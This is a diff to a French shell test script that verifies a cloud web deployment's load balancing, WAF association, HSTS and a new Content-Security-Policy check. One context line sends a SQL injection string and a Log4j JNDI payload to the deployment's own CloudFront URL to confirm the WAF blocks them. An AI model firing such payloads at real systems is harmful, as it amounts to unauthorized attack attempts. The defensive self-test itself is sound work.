@@ -23,8 +23,11 @@ NOMS=$(for _ in $(seq 1 20); do curl -s -m 10 "https://${CF}/" | grep -o "web-0[
 verifie T07.6 "Mesure : répartition de 20 requêtes entre les deux serveurs web" "web-01-${ENV}-TM web-02-${ENV}-TM" "$NOMS"
 verifie T07.7 "Mesure : WAF bloque une injection SQL et une attaque Log4j (JNDI)" "403 403" \
   "$(code "https://${CF}/?id=1%27%20OR%20%271%27%3D%271") $(code -H 'User-Agent: ${jndi:ldap://exemple.invalid/a}' "https://${CF}/")"
-verifie T07.8 "En-têtes de sécurité HTTPS (HSTS) ajoutés par CloudFront" "1" \
-  "$(curl -sI -m 10 "https://${CF}/" | grep -ci '^strict-transport-security')"
+ENT=$(curl -sI -m 10 "https://${CF}/")
+verifie T07.8 "En-têtes de sécurité HTTPS (HSTS) ajoutés par CloudFront" "1" "$(grep -ci '^strict-transport-security' <<<"$ENT")"
+# CSP (ZAP #4 : seule alerte moyenne) ; la page n'a ni script ni style en ligne
+verifie T07.14 "En-tête Content-Security-Policy restrictif (default-src 'none', aucun cadre)" "default-src 'none' frame-ancestors 'none'" \
+  "$(grep -i '^content-security-policy:' <<<"$ENT" | grep -o "default-src 'none'\|frame-ancestors 'none'" | tr '\n' ' ' | sed 's/ $//')"
 WAF=$(aws wafv2 get-web-acl-for-resource --resource-arn "$ALB" --output json)
 verifie T07.9 "WAF associé à l'ALB : limite de débit et 3 groupes de règles gérées" "waf-portail-${ENV}-TM 4" \
   "$(jq -r '"\(.WebACL.Name) \(.WebACL.Rules | length)"' <<<"$WAF")"
